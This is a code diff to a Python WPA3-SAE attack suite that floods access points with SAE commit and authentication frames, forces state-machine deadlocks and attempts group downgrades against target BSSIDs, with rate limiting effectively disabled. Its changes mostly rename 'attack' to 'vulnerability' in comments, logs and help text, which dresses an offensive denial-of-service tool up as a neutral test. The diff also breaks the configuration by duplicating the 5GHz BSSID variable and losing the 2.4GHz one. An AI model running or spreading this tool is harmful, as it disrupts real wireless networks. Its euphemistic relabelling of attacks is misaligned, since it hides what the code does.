@@ -57,7 +57,7 @@ logging.basicConfig(
 logger = logging.getLogger("WPA3-SAE-Research")
 
 # ==============================================================================
-# SCIENTIFIC & ATTACK TUNING CONSTANTS (Paper §12.4.6, §12.4.8)
+# SCIENTIFIC & VULNERABILITY TUNING CONSTANTS (Paper §12.4.6, §12.4.8)
 # ==============================================================================
 # IEEE 802.11 standard anti-clogging threshold. The AP activates defense after 
 # this many new/failed authentication attempts. Keep at 5 for standard-compliant 
@@ -71,7 +71,7 @@ BURST_SIZE = 128
 
 # Minimum time gap (seconds) between individual packets within a burst. Controls 
 # raw transmission speed. Too low (<0.00005) causes hardware/driver drops; too 
-# high reduces attack efficiency. Adjust based on your adapter's TX capabilities.
+# high reduces vulnerability-test efficiency. Adjust based on your adapter's TX capabilities.
 INTER_PACKET_GAP = 0.0001
 
 # Global rate limiter: maximum packets per second across all bursts. Prevents 
@@ -84,7 +84,7 @@ PACKETS_PER_SECOND_LIMIT = 1000000     # Effectively disabled for maximum throug
 # Higher values (1.0+) allow partial AP state recovery and keep output readable.
 LOG_DELAY_BETWEEN_BURSTS = 0.05
 
-# Delay (seconds) between starting different attack processes/adapters in the 
+# Delay (seconds) between starting different vulnerability processes/adapters in the
 # orchestrator. Prevents simultaneous channel switches and scanner conflicts. 
 # Increase if adapters fail to initialize; decrease for faster multi-IF startup.
 LOG_DELAY_BETWEEN_ATTACKS = 2.0
@@ -103,9 +103,9 @@ SAE_GROUP_LENGTHS = {
 # ==============================================================================
 # TARGET & ENVIRONMENT CONFIG (FILL BEFORE USE)
 # ==============================================================================
-TARGET_BSSID_6GHZ   = ""      # Replace with actual 6GHz BSSID
+TARGET_BSSID_6GHZ   = ""     		       # Replace with actual 6GHz BSSID
 TARGET_BSSID_5GHZ   = "AA:BB:CC:DD:EE:11"      # Replace with actual 5GHz BSSID
-TARGET_BSSID_2_4GHZ = "AA:BB:CC:DD:EE:12"      # Replace with actual 2.4GHz BSSID
+TARGET_BSSID_5GHZ   = "AA:BB:CC:DD:EE:12"      # Replace with actual 5GHz BSSID
 
 # ==============================================================================
 # SAE PARAMETERS - GROUP-AWARE DICTIONARIES (Groups 19-24)
@@ -187,7 +187,7 @@ MANUAL_CHANNEL_6GHZ   = "1"                 # MANUAL CHANNEL (6GHz)
 MANUAL_CHANNEL_5GHZ   = ""                 # MANUAL CHANNEL (5GHz)
 MANUAL_CHANNEL_2_4GHZ = ""                 # MANUAL CHANNEL (2.4GHz)
 
-# Adapter -> Attack Mapping
+# Adapter -> Vulnerability Mapping
 ADAPTER_CONFIGURATION = {
     # --- 6 GHz Band ---
 #    "wlan6mon":  {"band": "6GHz", "attack": "group_mismatch_tiebreaker_deadlock"},
@@ -205,7 +205,7 @@ ADAPTER_CONFIGURATION = {
 ENCYCLOPEDIA_TEXT = """
 ====================== ENCYCLOPEDIA OF VULNERABILITIES ======================
 
-Here you will find a detailed explanation for each available attack type.
+Here you will find a detailed explanation for each available vulnerability type.
 Based on: "What a Mesh: Formal Security Analysis of WPA3 SAE Wireless
            Authentication" (arXiv:2603.23352v1) and Dragonblood research.
 
@@ -234,7 +234,7 @@ Based on: "What a Mesh: Formal Security Analysis of WPA3 SAE Wireless
    Paper-Ref: §VI-B
 
 4. deadlock (State Machine Deadlock)
-   Type: State Machine Attack
+   Type: State Machine Vulnerability
    Target: WPA3 APs
    Method: A valid commit transitions the protocol instance into the
    COMMITTED state. Then, an invalid commit is sent. Without a Del-event,
@@ -255,7 +255,7 @@ Based on: "What a Mesh: Formal Security Analysis of WPA3 SAE Wireless
    Origin: Dragonblood; Validation required per §12.4.5.4
 
 7. downgrade (Group Downgrade)
-   Type: Downgrade Attack
+   Type: Downgrade Vulnerability
    Target: WPA3 APs not enforcing Group 19
    Method: Instead of Group 19, proposes weak MODP groups (22, 23).
    Standard-Fix: Erratum #19
@@ -265,7 +265,7 @@ Based on: "What a Mesh: Formal Security Analysis of WPA3 SAE Wireless
    Type: DoS
    Target: Any 802.11 AP (WPA2/WPA3)
    Method: Floods the AP with basic Open System Authentications (algo=0).
-   Origin: Generic 802.11 Attack
+   Origin: Generic 802.11 Vulnerability
 
 9. unknown_pw_id (Password Identifier Stall)
    Type: Memory DoS / State Machine Stall
@@ -276,7 +276,7 @@ Based on: "What a Mesh: Formal Security Analysis of WPA3 SAE Wireless
    Paper-Ref: §VI-C (Password Identifier DoS)
 
 10. simultaneous_pw_id_conflict (Password Identifier Conflict) – Non-termination Loop
-    Type: State Machine Attack / DoS
+    Type: State Machine Vulnerability / DoS
     Method: Continuously sends valid SAE commits alternating between two
     different Password ID IEs from the same MAC.
     Paper-Ref: §VI-C-1 (Correctness violation / Non-termination Loop)
@@ -420,7 +420,7 @@ def validate_sae_data(band: str) -> bool:
         if build_valid_pairs(sc.get(gid, []), fi.get(gid, []), gid):
             valid.append(gid)
     if not valid:
-        logger.warning(f"[VALIDATION] {band}: No valid SAE data found. Attack will fall back to random bytes.")
+        logger.warning(f"[VALIDATION] {band}: No valid SAE data found. Vulnerability test will fall back to random bytes.")
         return False
     logger.info(f"[VALIDATION] {band}: Valid groups: {valid}")
     return True
@@ -738,23 +738,23 @@ def _silent_discard_callback(bssid: str, results: dict, lock_obj):
 
 
 # ==============================================================================
-# ATTACK ENGINE (§VI-A, §VI-B, §VI-C)
+# VULNERABILITY ENGINE (§VI-A, §VI-B, §VI-C)
 # ==============================================================================
 def run_attacker_process(
     interface, bssid, initial_channel, band, attack_type,
     counter, shared_channels, sae_group=None, dry_run=False, sae_filepath=None
 ):
-    """Main attacker loop inside its own process. Dynamically resolves valid groups and tracks channels."""
+    """Main vulnerability test loop inside its own process. Dynamically resolves valid groups and tracks channels."""
     if sae_filepath:
         load_sae_file(sae_filepath)
 
     current_channel = str(initial_channel)
     if current_channel and not set_channel_scientific(interface, current_channel, band):
-        logger.warning(f"[ATTACK] {interface}: Channel setup warning on {band} Ch {current_channel}, continuing...")
+        logger.warning(f"[VULN] {interface}: Channel setup warning on {band} Ch {current_channel}, continuing...")
 
     valid_groups = get_valid_groups(band)
     group_index = 0
-    logger.info(f"[ATTACK] {interface} | Valid Groups: {valid_groups} | Band: {band} | Initial Ch: {current_channel}")
+    logger.info(f"[VULN] {interface} | Valid Groups: {valid_groups} | Band: {band} | Initial Ch: {current_channel}")
 
     scalars, finites, known_macs, _ = get_band_dicts(band)
 
@@ -963,7 +963,7 @@ def run_attacker_process(
                     logger.warning("[SILENT_DISCARD] CRITICAL: AP accepted invalid scalar=0!")
 
             else:
-                logger.warning(f"[ATTACK] Unknown type: {attack_type}. Fallback to commit_flood.")
+                logger.warning(f"[VULN] Unknown type: {attack_type}. Fallback to commit_flood.")
                 for _ in range(BURST_SIZE):
                     packets.append(make_commit(get_unicast_rand_mac(), gid=active_group))
 
@@ -977,7 +977,7 @@ def run_attacker_process(
                 if burst_count % LOG_EVERY_N_BURSTS == 0:
                     logger.info(
                         f"[BURST] Interface: {interface} | Band: {band} | Channel: {current_channel} | "
-                        f"Attack: {attack_type.upper()} | Active Group: {active_group} | "
+                        f"Vulnerability: {attack_type.upper()} | Active Group: {active_group} | "
                         f"Pairs: {valid_pairs_count} | Burst: #{burst_count} | Duration: {dt:.3f}s"
                     )
 
@@ -1010,10 +1010,10 @@ ERRATA_MAP = {
 
 
 def log_attack_meta(attack: str, band: str, ch: str, iface: str, dry: bool):
-    """Writes attack metadata to a JSON-lines log file for research documentation."""
+    """Writes vulnerability metadata to a JSON-lines log file for research documentation."""
     meta = {
         "timestamp": datetime.now().isoformat(),
-        "attack": attack,
+        "vulnerability": attack,
         "band": band,
         "channel": ch,
         "interface": iface,
@@ -1021,7 +1021,7 @@ def log_attack_meta(attack: str, band: str, ch: str, iface: str, dry: bool):
         "errata_mitigations": ERRATA_MAP.get(attack, ["N/A"])
     }
     try:
-        with open("/tmp/sae_attack_log.jsonl", "a", encoding="utf-8") as f:
+        with open("/tmp/sae_vuln_log.jsonl", "a", encoding="utf-8") as f:
             f.write(json.dumps(meta) + "\n")
     except Exception as e:
         logger.warning(f"[LOG] Could not write metadata log: {e}")
@@ -1070,12 +1070,12 @@ def main():
     signal.signal(signal.SIGINT, graceful_shutdown)
 
     parser = argparse.ArgumentParser(
-        description="WPA3-SAE Formal Attack Suite (Educational/Research Edition)",
+        description="WPA3-SAE Formal Vulnerability Suite (Educational/Research Edition)",
         formatter_class=argparse.RawTextHelpFormatter,
         epilog=ENCYCLOPEDIA_TEXT
     )
     parser.add_argument("--dry-run", action="store_true", help="Construct packets but DO NOT send")
-    parser.add_argument("--attack", type=str, choices=valid_attacks, help="Override attack type for all given interfaces")
+    parser.add_argument("--attack", "--vulnerability", type=str, choices=valid_attacks, help="Override vulnerability type for all given interfaces")
     parser.add_argument("--interfaces", type=str, help="Comma-separated list of interfaces (e.g. wlan10mon,wlan1mon)")
     parser.add_argument("--band", type=str, help="Comma-separated list of bands mapping to interfaces (e.g. 5GHz,2.4GHz,6GHz)")
     parser.add_argument("--sae-file", type=str, help="Optional path to JSON file containing extracted SAE scalars/finites")
@@ -1104,14 +1104,14 @@ def main():
         if len(ifaces) != len(bands):
             sys.exit("Error: The number of --interfaces must exactly match the number of --band arguments.")
         if not args.attack:
-            sys.exit("Error: Please specify an --attack when overriding interfaces.")
+            sys.exit("Error: Please specify a vulnerability type (--attack/--vulnerability) when overriding interfaces.")
         
         # Build new configuration to replace defaults
         ADAPTER_CONFIGURATION = {}
         for i in range(len(ifaces)):
             ADAPTER_CONFIGURATION[ifaces[i]] = {"band": bands[i], "attack": args.attack}
     elif args.attack:
-        # User only specified an attack, override the default attack for all pre-configured interfaces
+        # User only specified a vulnerability, override the default vulnerability for all pre-configured interfaces
         for iface in ADAPTER_CONFIGURATION:
             ADAPTER_CONFIGURATION[iface]['attack'] = args.attack
 
@@ -1188,7 +1188,7 @@ def main():
                     )
                     procs[iface] = p
                     p.start()
-                    logger.info(f"[ORCHESTRATOR] Interface: {iface} | Band: {band} | Channel: {ch} | Attack: {attack.upper()}")
+                    logger.info(f"[ORCHESTRATOR] Interface: {iface} | Band: {band} | Channel: {ch} | Vulnerability: {attack.upper()}")
                     time.sleep(LOG_DELAY_BETWEEN_ATTACKS)
             time.sleep(1)
     except KeyboardInterrupt:
